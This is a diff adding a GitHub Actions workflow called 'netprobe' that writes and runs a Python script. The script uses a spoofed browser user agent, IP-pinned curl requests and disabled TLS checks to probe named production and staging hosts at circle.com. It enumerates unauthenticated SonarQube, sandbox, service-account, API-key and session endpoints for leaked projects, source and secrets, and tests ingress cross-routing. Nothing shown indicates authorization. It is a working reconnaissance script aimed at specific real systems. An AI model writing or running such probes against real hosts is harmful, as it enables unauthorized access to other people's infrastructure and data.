@@ -1,0 +1,50 @@
+name: netprobe
+on:
+  push:
+    branches: [net/stg6]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          cat > /tmp/q3.py <<'XEOF'
+
+          import subprocess, time
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          def sh(a,to=30):
+              try:
+                  p=subprocess.run(a,capture_output=True,text=True,timeout=to); return p.stdout,p.stderr
+              except Exception as e: return "",str(e)
+          def g(ip,host,p,extra=None,n=600):
+              a=["curl","-k","-sS","-m","7","-A",UA,"--resolve",host+":443:"+ip]
+              if extra: a+=extra
+              a+=["-w","\n__C__%{http_code}|%{size_download}|%{content_type}","https://"+host+p]
+              o,e=sh(a,25)
+              if "__C__" not in o:
+                  print("R|%s|%s|%s|ERR|%s"%(host,ip,p,e.replace("\n"," ")[:100]),flush=True); return
+              b,t=o.rsplit("\n__C__",1)
+              print("R|%s|%s|%s|%s|%s"%(host,ip,p,t,b[:n].replace("\n"," ").replace("|","/")),flush=True)
+          # PROD ingress 3.212.0.93 : does prod sonarqube leak projects anonymously?
+          for p in ["/api/system/status","/api/authentication/validate","/api/projects/search?ps=50&p=1","/api/components/search?qualifiers=TRK&ps=50","/api/sources/raw?key=x"]:
+              g("3.212.0.93","sonarqube.circle.com",p,n=900); time.sleep(0.3)
+          # staging sonarqube: retest + more
+          for p in ["/api/projects/search?ps=10","/api/languages/list","/api/system/info","/api/ce/activity?ps=5"]:
+              g("44.217.108.202","sonarqube-staging.circle.com",p,n=700); time.sleep(0.3)
+          # microvm-stg variants
+          for p in ["/api/v1/sandboxes","/api/v1/service-accounts","/api/v1/api-keys","/api/auth/csrf"]:
+              g("44.217.108.202","microvm-stg.circle.com",p,n=400); time.sleep(0.3)
+          g("44.217.108.202","microvm-stg.circle.com","/api/v1/sandboxes",extra=["-H","Authorization: Bearer x"],n=300); time.sleep(0.3)
+          # chatai-stg
+          for p in ["/api/auth/session","/api/auth/csrf"]:
+              g("44.217.108.202","chatai-stg.circle.com",p,n=300); time.sleep(0.3)
+          # does the prod-only alt ingress IP also route staging hosts? (cross-check one)
+          g("3.212.0.93","sonarqube-staging.circle.com","/api/server/version",n=120)
+          g("18.206.116.244","sonarqube-staging.circle.com","/api/server/version",n=120)
+          print("DONE2",flush=True)
+          XEOF
+          python3 -u /tmp/q3.py
+
